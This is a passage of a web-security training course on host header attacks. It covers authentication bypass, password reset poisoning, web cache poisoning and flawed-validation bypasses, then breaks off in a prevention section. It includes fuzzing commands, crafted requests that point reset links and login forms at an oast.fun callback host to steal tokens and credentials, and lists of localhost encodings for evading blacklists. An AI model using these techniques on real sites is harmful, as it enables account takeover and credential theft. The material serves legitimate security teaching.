+<p>Web applications need to know the domain they are hosted on to generate absolute links, which are required in different situations, such as password reset links. If the domain is not stored in a configuration file and the web application uses the host header to generate absolute links without proper checks, it may be vulnerable to a vulnerability known as <code>password reset poisoning</code>.</p>
+<p>In a real-world setting where a web application is hosted on the publicly accessible internet, host header vulnerabilities can be difficult to test for and detect, as it may be impossible to send requests with arbitrary host headers to the target. That is because of intermediate systems such as CDNs, which route the request based on the host header. Therefore, if the host header contains an invalid value, the intermediary system may not know where to route the traffic and may either drop the request or respond with an error. However, in these scenarios, host header attacks might still be exploitable when combined with other attack vectors, such as web cache poisoning.</p>
+<hr>
+<h2 id="section-7-h2-3" class="anchored">Override Headers</h2>
+<p>When discussing host header attacks, it is important to consider that there are other headers with a similar meaning to the host header that web servers may support and can thus be exploited for host header attacks. These headers are called <code>Override Headers</code> because they override the meaning of the original host header. Override headers include:</p>
+<ul>
+<li>X-Forwarded-Host</li>
+<li>X-HTTP-Host-Override</li>
+<li>Forwarded</li>
+<li>X-Host</li>
+<li>X-Forwarded-Server</li>
+</ul>
+<p>Perhaps there are scenarios where validation is in place but only applied to the host header, not to override headers. If the web application supports override headers, this could lead to validation bypasses and enable host header attacks.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Authentication Bypass<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Exploiting host header attacks is not trivial in most cases. For some host header attacks, we need to understand how the web application works, how it uses the host header, and which values we need to inject to bypass checks.</p>
+<p>In our first host header attack example, we will examine a simple vulnerable web application that performs an authentication check based on the host header.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">Identification &amp; Exploitation</h2>
+<p>When accessing the web application, we can see a simple website with an admin area:</p>
+<p><img class="md-image" src="../../assets/media/bf/bf48e6bfb0c23085.webp" alt="Simple Website page with navigation tabs for Home and Admin Area. Contains a Lorem Ipsum text section and a news update: &quot;We have added an admin area!&quot;." width="1127" height="278" loading="lazy" decoding="async" data-full="../../assets/media/bf/bf48e6bfb0c23085.webp" data-caption="Simple Website page with navigation tabs for Home and Admin Area. Contains a Lorem Ipsum text section and a news update: &quot;We have added an admin area!&quot;."></p>
+<p>However, when we attempt to access the admin area at <code>/admin.php</code>, we notice that we are unauthorized to do so:</p>
+<p><img class="md-image" src="../../assets/media/cf/cfe448e582aa7361.webp" alt="Simple Website page with navigation tabs for Home and Admin Area. Admin Area section displays &quot;Unauthorized! The admin area can only be accessed locally!&quot; News update: &quot;We have added an admin area!&quot;." width="1130" height="218" loading="lazy" decoding="async" data-full="../../assets/media/cf/cfe448e582aa7361.webp" data-caption="Simple Website page with navigation tabs for Home and Admin Area. Admin Area section displays &quot;Unauthorized! The admin area can only be accessed locally!&quot; News update: &quot;We have added an admin area!&quot;."></p>
+<p>The web application displays an error that states <code>The admin area can only be accessed locally!</code>. That warning is phrased in a way that suggests the admin area can only be accessed from the internal network of the web application. How does the web application check whether a request comes from an internal network or an external source?</p>
+<p>The most apparent option would be to check the IP address of the request. This can be done in PHP using the <code>$_SERVER['REMOTE_ADDR']</code> variable. However, checking the source IP address may cause issues if the site is behind a reverse proxy. Another way would be to check the host header, which leaves the web application vulnerable to host header attacks.</p>
+<p>When we set the host header to <code>localhost</code>, indicating that the website was accessed locally, we can bypass the authentication check and access the admin area:</p>
+<p><img class="md-image" src="../../assets/media/eb/ebe8b3e1e60f0aab.webp" alt="HTTP GET request to /admin.php on localhost. Response includes HTML with &quot;Admin Area&quot; and &quot;Welcome Admin!&quot; message." width="1600" height="250" loading="lazy" decoding="async" data-full="../../assets/media/eb/ebe8b3e1e60f0aab.webp" data-caption="HTTP GET request to /admin.php on localhost. Response includes HTML with &quot;Admin Area&quot; and &quot;Welcome Admin!&quot; message."></p>
+<h2 id="section-8-h2-2" class="anchored">Fuzzing</h2>
+<p>If the web application accepts only specific IP addresses of an internal network, manual testing is impossible due to the large number of private IP addresses. However, we can fuzz the host header to check if we can bypass the authentication check. For instance, if we want to create a wordlist of the <code>192.168.0.0-192.168.255.255</code> private IP address range, we could use a bash script similar to the following:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash"><span class="hljs-keyword">for</span> a <span class="hljs-keyword">in</span> {0..255}; <span class="hljs-keyword">do</span>
+    <span class="hljs-keyword">for</span> b <span class="hljs-keyword">in</span> {0..255}; <span class="hljs-keyword">do</span>
+        <span class="hljs-built_in">echo</span> <span class="hljs-string">"192.168.<span class="hljs-variable">$a</span>.<span class="hljs-variable">$b</span>"</span>
+    <span class="hljs-keyword">done</span>
+<span class="hljs-keyword">done</span> &gt; ips.txt
+</code></pre></div><p>We can then use a fuzzer like <a href="https://github.com/ffuf/ffuf" target="_blank" rel="noopener noreferrer">ffuf</a> to fuzz the host header for IP addresses that bypass the host header check:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -u http://IP:PORT/admin.php -w ips.txt -H 'Host: FUZZ' -fs 752
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v1.4.1-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://IP:PORT/admin.php
+ :: Wordlist         : FUZZ: ips.txt
+ :: Header           : Host: FUZZ
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,302,307,401,403,405,500
+ :: Filter           : Response size: 752
+________________________________________________
+
+192.168.178.28          [Status: 200, Size: 747, Words: 49, Lines: 36, Duration: 0ms]
+192.168.178.32          [Status: 200, Size: 747, Words: 49, Lines: 36, Duration: 0ms]
+192.168.178.156         [Status: 200, Size: 747, Words: 49, Lines: 36, Duration: 0ms]
+</code></pre></div><p>For more information on fuzzing with ffuf, have a look at the <a href="https://academy.hackthebox.com/module/details/54" target="_blank" rel="noopener noreferrer">Attacking Web Applications with Ffuf</a> module.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Password Reset Poisoning<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>The first step of exploiting host header attacks is to determine if and how a web application uses the host header. To do that, we can manipulate the host header in a request and check for changes in the response. Do changes in the host header influence the response? If yes, how? Is there a way to exploit these changes by manipulating the host header in a certain way? If a web application uses absolute links anywhere, it should be tested for host header vulnerabilities.</p>
+<p>Password reset poisoning is a reasonably common vulnerability resulting from the improper use of the host header to construct password reset links.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Identification</h2>
+<p>After starting the exercise below, we see a simple web application that presents a login screen. After logging in with the provided credentials, the page displays some basic user information:</p>
+<p><img class="md-image" src="../../assets/media/69/693b4819bd6de7fc.webp" alt="Web page showing status &quot;logged in&quot; with email htb-stdnt@httpattacks.htb. Description: &quot;This is the user for HackTheBox Academy students.&quot; Navigation includes Home, About, Contact, and Log out." width="1304" height="433" loading="lazy" decoding="async" data-full="../../assets/media/69/693b4819bd6de7fc.webp" data-caption="Web page showing status &quot;logged in&quot; with email htb-stdnt@httpattacks.htb. Description: &quot;This is the user for HackTheBox Academy students.&quot; Navigation includes Home, About, Contact, and Log out."></p>
+<p>There does not seem to be anything interesting here, so let's move on. When investigating the network traffic, we can see that the web application uses absolute links to load stylesheets and script files. We can test for a potential host header injection by sending a request with a manipulated host header and checking whether the web application uses this manipulated host header to construct absolute links:</p>
+<p><img class="md-image" src="../../assets/media/33/33f62fd780f73128.webp" alt="HTTP GET request to /login.php on evil.htb. Response includes HTML with links to stylesheets: bootstrap.min.css and signin.css." width="1600" height="164" loading="lazy" decoding="async" data-full="../../assets/media/33/33f62fd780f73128.webp" data-caption="HTTP GET request to /login.php on evil.htb. Response includes HTML with links to stylesheets: bootstrap.min.css and signin.css."></p>
+<p>In the above screenshot, we can see that a manipulated host header with the value <code>evil.htb</code> results in the website reflecting the value in the URLs for the stylesheets. That is because the web application uses the host header to determine the domain for absolute links. This, by itself, is not an exploitable vulnerability, however. In this lab, we cannot send special characters in the host header to escalate this to an XSS because the web server rejects requests with such invalid host headers. Besides, without an additional vulnerability such as web cache poisoning, we cannot force a victim's browser to send a request with a manipulated host header. Therefore, a reflected XSS attack via the host header by itself is not exploitable.</p>
+<p>Let's investigate the password reset functionality. When we reset our password, we get the following message:</p>
+<p><img class="md-image" src="../../assets/media/b1/b1ded1d5d1b5aea8.webp" alt="Email input form with &quot;Submit&quot; button. Message displayed: &quot;Success! Details have been sent via email.&quot;" width="1222" height="292" loading="lazy" decoding="async" data-full="../../assets/media/b1/b1ded1d5d1b5aea8.webp" data-caption="Email input form with &quot;Submit&quot; button. Message displayed: &quot;Success! Details have been sent via email.&quot;"></p>
+<p>So the web application most likely sends a password reset link via email. In this lab, we do not have access to an email account; however, a quick look behind the scenes reveals that the web application does indeed send an email looking like this:</p>
+<p><img class="md-image" src="../../assets/media/c5/c5c97d043697ab4f.webp" alt="Email with subject &quot;Password Reset&quot; to htb-stdnt@httpattacks.htb. Contains a link to reset password: 127.0.0.1:8000/pw_reset.php?token=...." width="1484" height="209" loading="lazy" decoding="async" data-full="../../assets/media/c5/c5c97d043697ab4f.webp" data-caption="Email with subject &quot;Password Reset&quot; to htb-stdnt@httpattacks.htb. Contains a link to reset password: 127.0.0.1:8000/pw_reset.php?token=...."></p>
+<p>We successfully identified that the web application uses the host header to construct absolute links. Additionally, we know that the application sends password reset links with a password reset token via email. How could we exploit this?</p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Exploitation</h2>
+<p>To successfully exploit password reset poisoning, we need to send a password reset request with the victim's email address and a manipulated host header that points to a domain under our control. The web application uses the manipulated host header to construct the password reset link such that the link points to our domain. When the victim now clicks the password reset link, we will be able to see the request on our domain. Most importantly, the request contains the victim's password reset token in the URL. This allows us to steal the reset token, reset the victim's password, and then take over their account.</p>
+<p>Let's execute a password reset poisoning attack against the admin user with the email address <code>admin@httpattacks.htb</code> on our vulnerable web application. To exfiltrate the data, we can use a tool like Burp Collaborator, which is only available in the <code>Burp Professional</code> license, or the free tool <a href="https://github.com/projectdiscovery/interactsh" target="_blank" rel="noopener noreferrer">Interactsh</a>. In particular, we can use the browser version which is available here: <a href="https://app.interactsh.com/" target="_blank" rel="noopener noreferrer">https://app.interactsh.com/</a>. After a couple of seconds, we obtain a domain name that we can then use in the host header in the password reset request for the admin user:</p>
+<p><img class="md-image" src="../../assets/media/46/46b3da16450d9c7a.webp" alt="HTTP POST request to /reset.php on cfatjbh2vtc0000rfn0gg8ipj8ryyyybb.oast.fun. Includes username admin@httpattacks.htb. Response is 200 OK with server details and cache control headers." width="1600" height="240" loading="lazy" decoding="async" data-full="../../assets/media/46/46b3da16450d9c7a.webp" data-caption="HTTP POST request to /reset.php on cfatjbh2vtc0000rfn0gg8ipj8ryyyybb.oast.fun. Includes username admin@httpattacks.htb. Response is 200 OK with server details and cache control headers."></p>
+<p>The web application sends a password reset link to the admin user using an absolute link that it constructed from the manipulated host header we provided. When the admin user clicks the link, we can see the request on the Interactsh website:</p>
+<p><img class="md-image" src="../../assets/media/4a/4a0b5a272eb424b2.webp" alt="HTTP GET request to /pw_reset.php with token on cezg3yf2vtc00000dhy0g8xab9cyyyyyb.oast.fun. Connection set to close, content type is application/x-www-form-urlencoded" width="1283" height="296" loading="lazy" decoding="async" data-full="../../assets/media/4a/4a0b5a272eb424b2.webp" data-caption="HTTP GET request to /pw_reset.php with token on cezg3yf2vtc00000dhy0g8xab9cyyyyyb.oast.fun. Connection set to close, content type is application/x-www-form-urlencoded"></p>
+<p>We can now use the admin user's password reset token to reset the password and log in with the admin account.</p>
+<p>Password reset poisoning is a vulnerability that requires user interaction, as the victim needs to click the poisoned link to enable the attacker to steal the password reset token. Most web applications use HTML to format emails and, in particular, links. HTML code may obfuscate the link's target URL, so that victims might not notice the poisoned domain name until after they have already clicked the link. However, at that point, it is too late as the attacker has already obtained the password reset token.</p>
+<hr>
+<h2 id="section-9-h2-3" class="anchored">Solving the lab</h2>
+<p>Due to technical limitations, the lab does not have access to the public internet. Thus, we cannot use <a href="https://app.interactsh.com/" target="_blank" rel="noopener noreferrer">https://app.interactsh.com/</a> to exfiltrate data, as it cannot be accessed from the lab instance. Instead, the lab contains a custom implementation on the virtual host <code>interactsh.local</code>. All requests to <code>interactsh.local</code> are logged, just like <a href="https://app.interactsh.com/" target="_blank" rel="noopener noreferrer">https://app.interactsh.com/</a> logs all requests to the generated subdomain. To retrieve the logged requests, we have to access the URL <code>/log</code> on the virtual host <code>interactsh.local</code>.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Web Cache Poisoning<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Host header attacks are frequently combined with web cache poisoning vulnerabilities in real-world attack vectors. If the web application uses an unkeyed header to construct absolute links, the web cache can potentially be poisoned. However, the host header is often part of the cache key, making web cache poisoning unlikely to be exploitable unless the web server accepts override headers. When the web application supports override headers to construct links, and these headers are unkeyed, web cache poisoning becomes potentially exploitable.</p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">Identification</h2>
+<p>After starting the web application in the exercise below, we see a login view. Since we do not have credentials, there is not much we can do at this point. So let's investigate the web application for keyed parameters. We can apply the same logic from the previous sections to determine that both the path and the host header are keyed. There are no GET parameters to test.</p>
+<p>Additionally, we can see that the web application uses the host header to construct the absolute URL of a JavaScript import and the action of the login form:</p>
+<p><img class="md-image" src="../../assets/media/1b/1badde59a5ecc2e5.webp" alt="HTTP GET request to /login.php on testhost.htb. Response includes HTML form with action to http://testhost.htb/login.php, method &quot;post&quot;, and heading &quot;Please sign in&quot;." width="1600" height="185" loading="lazy" decoding="async" data-full="../../assets/media/1b/1badde59a5ecc2e5.webp" data-caption="HTTP GET request to /login.php on testhost.htb. Response includes HTML form with action to http://testhost.htb/login.php, method &quot;post&quot;, and heading &quot;Please sign in&quot;."></p>
+<p>Since the host header is keyed, it alone is not sufficient to poison the cache for other users. However, if we try to inject override headers, the web application prefers the override header <code>X-Forwarded-Host</code> over the host header. Applying the same testing logic, we can deduce that the X-Forwarded-Host header is unkeyed, making the web application vulnerable to web cache poisoning. Keep in mind that we need to use a fresh value for the host header to act as a cache buster:</p>
+<p><img class="md-image" src="../../assets/media/88/88f084fd0a243060.webp" alt="HTTP GET request to /login.php on freshvalue.htb with X-Forwarded-Host: evil.htb. Response includes HTML form with action to http://evil.htb/login.php, method &quot;post&quot;, and heading &quot;Please sign in&quot;." width="1600" height="205" loading="lazy" decoding="async" data-full="../../assets/media/88/88f084fd0a243060.webp" data-caption="HTTP GET request to /login.php on freshvalue.htb with X-Forwarded-Host: evil.htb. Response includes HTML form with action to http://evil.htb/login.php, method &quot;post&quot;, and heading &quot;Please sign in&quot;."></p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Exploitation</h2>
+<p>We could exploit this in two different ways:</p>
+<ul>
+<li>Since the web application uses our malicious input for a JavaScript import, we could point it to a server under our control, host a script file, and execute an XSS attack against all users who get served the poisoned cache</li>
+<li>Since the web application also uses our malicious input for the action of the login form, we could point it to a server under our control and wait for a user to log in. This would send the login credentials to our server</li>
+</ul>
+<p>We will implement the second approach. To do that, let's use <code>interact.sh</code> again: <a href="https://app.interactsh.com/" target="_blank" rel="noopener noreferrer">https://app.interactsh.com/</a>. Copy the domain generated by interact.sh to the X-Forwarded-Host header. Now we just need to know the host header that other users are using for the application. In a real-world setting, this value would be obvious as we already know the target's URL, for instance, <code>www.hackthebox.com</code>. In our case, let's assume the domain is <code>admin.hostheaders.htb</code>. So the full request to poison the cache looks like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/login.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>admin.hostheaders.htb
+<span class="hljs-attribute">X-Forwarded-Host</span><span class="hljs-punctuation">: </span>cf187gp2vtc0000b03cgg8owd3ayyyyyb.oast.fun
+
+
+</code></pre></div><p>We should send the request twice and ensure that the second request is a cache hit. Now we just have to wait for another user to log in. After some time, we should see a request on <code>interact.sh</code> containing the administrator's credentials:</p>
+<p><img class="md-image" src="../../assets/media/4e/4e9281ce391dde00.webp" alt="HTTP POST request to /login.php on cf187gp2vtc00000b3ceg8owd3ayyyyyb.oast.fun. Includes headers for accept, encoding, and user-agent. Contains username admin and a password." width="1292" height="351" loading="lazy" decoding="async" data-full="../../assets/media/4e/4e9281ce391dde00.webp" data-caption="HTTP POST request to /login.php on cf187gp2vtc00000b3ceg8owd3ayyyyyb.oast.fun. Includes headers for accept, encoding, and user-agent. Contains username admin and a password."></p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Bypassing Flawed Validation<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>If a web application uses the host header for any purpose, it is not uncommon for the application to implement certain checks to attempt to catch requests with manipulated host headers. In this section, we will examine a flawed validation function that leaves the web application vulnerable to host header attacks.</p>
+<hr>
+<h2 id="section-11-h2-1" class="anchored">Identification</h2>
+<p>Let's assume our target web application resides at <code>bypassingchecks.htb</code>. When we visit the domain, we can see a simple web application that tells us that it implements host header validation:</p>
+<p><img class="md-image" src="../../assets/media/e3/e3954facf889695b.webp" alt="Simple Website page with navigation tabs for Home and Admin Area. Contains a Lorem Ipsum text section and a news update: &quot;We have implemented host-header validation to protect us from hackers!&quot;." width="1322" height="283" loading="lazy" decoding="async" data-full="../../assets/media/e3/e3954facf889695b.webp" data-caption="Simple Website page with navigation tabs for Home and Admin Area. Contains a Lorem Ipsum text section and a news update: &quot;We have implemented host-header validation to protect us from hackers!&quot;."></p>
+<p>Looking at the network traffic in Burp, we can see that the application uses absolute URLs to load resources such as stylesheets and script files:</p>
+<p><img class="md-image" src="../../assets/media/43/43aa1774f6d30ed6.webp" alt="HTTP GET request to / on bypassingchecks.htb. Response includes HTML with title &quot;Welcome&quot;, a stylesheet link to style.css, and a script source main.js." width="1600" height="218" loading="lazy" decoding="async" data-full="../../assets/media/43/43aa1774f6d30ed6.webp" data-caption="HTTP GET request to / on bypassingchecks.htb. Response includes HTML with title &quot;Welcome&quot;, a stylesheet link to style.css, and a script source main.js."></p>
+<p>However, when we attempt to send a request with an arbitrary host header, the application responds with an error message, indicating that some sort of host header validation is implemented:</p>
+<p><img class="md-image" src="../../assets/media/4a/4ab3b3536ec8dc1d.webp" alt="HTTP GET request to / on evil.htb. Response is 200 OK with message &quot;Host Header attack detected!&quot;." width="1600" height="218" loading="lazy" decoding="async" data-full="../../assets/media/4a/4ab3b3536ec8dc1d.webp" data-caption="HTTP GET request to / on evil.htb. Response is 200 OK with message &quot;Host Header attack detected!&quot;."></p>
+<hr>
+<h2 id="section-11-h2-2" class="anchored">Exploitation</h2>
+<p>To bypass the implemented filters, we need to consider how they might work and identify potential loopholes. We can deduce from the behavior that the web application probably implements a filter that checks the supplied host header against a pre-configured domain stored in a configuration file. Supplying an arbitrary domain in the host header will thus be caught by the filter. However, there may be other ways to bypass it.</p>
+<p>For instance, since web applications may run on a non-default port during testing, the validation function that parses the host header might fail to include the port. We could try this by specifying an arbitrary port in the host header:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>bypassingchecks.htb:1337
+
+</code></pre></div><p>The web application does not respond with an error message but accepts the supplied host header and constructs the absolute links with the incorrect port we provided. If we could combine this with a web cache poisoning attack, the result would be a defacement attack, where the target website is defaced by malicious input. If we display the response in the browser, we can see that the website now looks completely different. That is because the link to the stylesheet is broken and does not load the stylesheet properly. This also affects the script file loaded with an absolute link, thus also potentially breaking the functionality of the target site:</p>
+<p><img class="md-image" src="../../assets/media/dc/dcc7e4619d857bb8.webp" alt="Simple Website page with links to Home and Admin Area. Contains a Lorem Ipsum text section." width="1600" height="208" loading="lazy" decoding="async" data-full="../../assets/media/dc/dcc7e4619d857bb8.webp" data-caption="Simple Website page with links to Home and Admin Area. Contains a Lorem Ipsum text section."></p>
+<p>However, a defacement attack does not allow us to target other users directly. Another common flaw in host header validation is that only the domain's suffix is checked, which allows subdomains to pass host header validation as well. However, if the filter does not correctly verify that the host header indeed contains a subdomain of the target domain, we may be able to supply a host header that contains the intended domain as a postfix. For instance, we can trick the filter by sending a request like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>evilbypassingchecks.htb
+
+</code></pre></div><p>We can register the domain <code>evilbypassingchecks.htb</code>, which is entirely independent of the domain <code>bypassingchecks.htb</code>, and then exploit the host header attack vectors discussed previously, such as web cache poisoning or password reset poisoning.</p>
+<h4>Bypassing Blacklists</h4>
+<p>While the above example implements a (flawed) whitelist approach, some applications also implement a less secure blacklist approach. Blacklist implementations are generally easier to bypass since they only block what the developers explicitly intended. Assume that a web application implements a blacklist filter for the host header that prevents access with a host header containing <code>localhost</code> or something equivalent. The most trivial blacklist may only contain <code>localhost</code> and <code>127.0.0.1</code>. However, there are many other values with the same meaning that an attacker could use to bypass this blacklist.</p>
+<p>For instance, an attacker can supply the IP address in hexadecimal encoding: <code>0x7f000001</code>. We can verify that this is indeed equivalent to localhost by running the <code>ping</code> command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ping 0x7f000001 -c 1
+
+PING 0x7f000001 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.032 ms
+
+--- 0x7f000001 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.032/0.032/0.032/0.000 ms
+</code></pre></div><p>We can see that <code>0x7f000001</code> gets resolved to localhost. The following is a list of additional options we could provide to bypass such a filter. We can again run a ping command with these values to confirm that they are equivalent to localhost:</p>
+<ul>
+<li>Decimal encoding: <code>2130706433</code></li>
+<li>Hex encoding: <code>0x7f000001</code></li>
+<li>Octal encoding: <code>0177.0000.0000.0001</code></li>
+<li>Zero: <code>0</code></li>
+<li>Short form: <code>127.1</code></li>
+<li>IPv6: <code>::1</code></li>
+<li>IPv4 address in IPv6 format: <code>[0:0:0:0:0:ffff:127.0.0.1]</code> or <code>[::ffff:127.0.0.1]</code></li>
+<li>External domain that resolves to localhost: <code>localtest.me</code></li>
+</ul>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Host Header Attacks Prevention<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>After discussing various methods for identifying and exploiting host header vulnerabilities, let's examine how we can protect ourselves against these attacks. Improper handling of the host header, combined with missing or flawed validation, is typically the source of host header attacks. In this section, we will examine samples of vulnerable code and configurations and discuss how to patch them.</p>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">Insecure Configurations</h2>
+<h4>Blind Trust in the Host Header</h4>
+<p>The simplest and most obvious host header attacks arise from web applications that blindly trust the host header. This is quite rare in the real world, but it can happen if the developer is unaware that the user can manipulate the host header arbitrarily. Let's have a look at the following code snippet:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$headers</span> = <span class="hljs-title function_ invoke__">getallheaders</span>();
+<span class="hljs-variable">$host_header</span> = <span class="hljs-variable">$headers</span>[<span class="hljs-string">'Host'</span>];
+
+<span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">is_local_request</span>(<span class="hljs-variable">$host_header</span>)) {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">"Welcome Admin!"</span>;
+} <span class="hljs-keyword">else</span> {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">"Unauthorized! The admin area can only be accessed locally!"</span>;
+    <span class="hljs-keyword">die</span>();
+}
+</code></pre></div><p>If the function <code>is_local_request</code> only checks whether the host header is in a list of trusted values, this code is obviously vulnerable: an attacker can simply brute-force or deduce a trusted value and bypass authentication, as discussed a few sections ago. Generally, authentication checks should never rely on the host header. If the source of a request is needed, the remote IP address can be obtained by accessing <code>$_SERVER['REMOTE_ADDR']</code> in PHP. However, <code>an authentication process should generally rely on a secure authentication mechanism</code> such as password authentication with a secure password. Additionally, if a web application should be accessible only from a local network, external access must be restricted with firewall rules.</p>
+<p>In particular, internal web applications should not be run on the same web server as external web applications and exposed publicly because this would allow access to internal web applications via virtual-host brute-forcing.</p>
+<h4>Improper Host Header Validation</h4>
+<p>Generally, a web application should avoid using the host header to alter the response content. In most cases, it is sufficient to store the web application's domain in a config file and use this value whenever an absolute URL needs to be constructed. The administrator should set this value during the initial setup of the web application. However, such a setting can still lead to vulnerabilities if the URL is checked improperly:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">check_host</span>(<span class="hljs-params"><span class="hljs-variable">$host_header</span></span>) </span>{
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">str_ends_with</span>(<span class="hljs-variable">$host_header</span>, <span class="hljs-title function_ invoke__">get_config_value</span>(<span class="hljs-string">'domain'</span>));
+}
+
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">create_reset_link</span>(<span class="hljs-params"><span class="hljs-variable">$user</span>, <span class="hljs-variable">$host_header</span></span>) </span>{
+	<span class="hljs-variable">$token</span> = <span class="hljs-title function_ invoke__">generate_reset_token</span>(<span class="hljs-variable">$user</span>);
+
+	<span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">check_host</span>(<span class="hljs-variable">$host_header</span>)) {
+		<span class="hljs-keyword">return</span> <span class="hljs-string">"http://"</span> . <span class="hljs-variable">$host_header</span> . <span class="hljs-string">"/pw_reset.php?token="</span> . <span class="hljs-variable">$token</span>;
+	}
+	
+	<span class="hljs-keyword">return</span> <span class="hljs-string">"http://"</span> . <span class="hljs-title function_ invoke__">get_config_value</span>(<span class="hljs-string">'domain'</span>) . <span class="hljs-string">"/pw_reset.php?token="</span> . <span class="hljs-variable">$token</span>;
+}
+</code></pre></div><p>In the above code, the web application uses the host header to construct a password reset link. The header is checked against a domain name stored in the web application's configuration. However, this check is conducted improperly, which can lead to a potential password reset poisoning vulnerability. Since it is only checked if the host header ends with the stored domain, presumably to whitelist all subdomains of the configured domain as well, an attacker can bypass this check. He can do so by registering a domain with the configured domain as a postfix. For instance, if the web application stored the domain <code>vulndomain.htb</code>, an attacker can bypass the check by setting the host header to <code>evilvulndomain.htb</code> and conducting a password reset attack by registering this domain and stealing password reset tokens.</p>
+<p>To fix this, web applications should rely entirely on the domain stored in the configuration:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">create_reset_link</span>(<span class="hljs-params"><span class="hljs-variable">$user</span>, <span class="hljs-variable">$host_header</span></span>) </span>{
+	<span class="hljs-variable">$token</span> = <span class="hljs-title function_ invoke__">generate_reset_token</span>(<span class="hljs-variable">$user</span>);	
+	<span class="hljs-keyword">return</span> <span class="hljs-string">"http://"</span> . <span class="hljs-title function_ invoke__">get_config_value</span>(<span class="hljs-string">'domain'</span>) . <span class="hljs-string">"/pw_reset.php?token="</span> . <span class="hljs-variable">$token</span>;
+}
+</code></pre></div><p>This way, an attacker cannot influence the domain using the host header. If the host header is required, it is essential to perform exact validation, rather than just prefix or postfix checks.</p>
+<h4>Further Remarks</h4>
+<p>To conclude this section, here are some general points to remember when web applications handle the host header.</p>
+<p>Firstly, <code>relative URLs should be preferred</code> whenever possible since they are unaffected by the attacks discussed in the previous sections. However, sometimes we need to use absolute URLs. For instance, in password reset emails, absolute links are required. As previously discussed, the web application's domain should be configured by the administrator during initial setup and stored in a configuration file. This value can then be used to construct absolute URLs as needed.</p>
+<p>Additionally, <code>the web server should be configured not to support any override headers</code>. This can make potential host header attack vectors harder to exploit or prevent them entirely.</p>
+<p>Another important measure to prevent host header attacks is to patch issues related to the host header, even if they seem unexploitable. Consider the following simplified example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
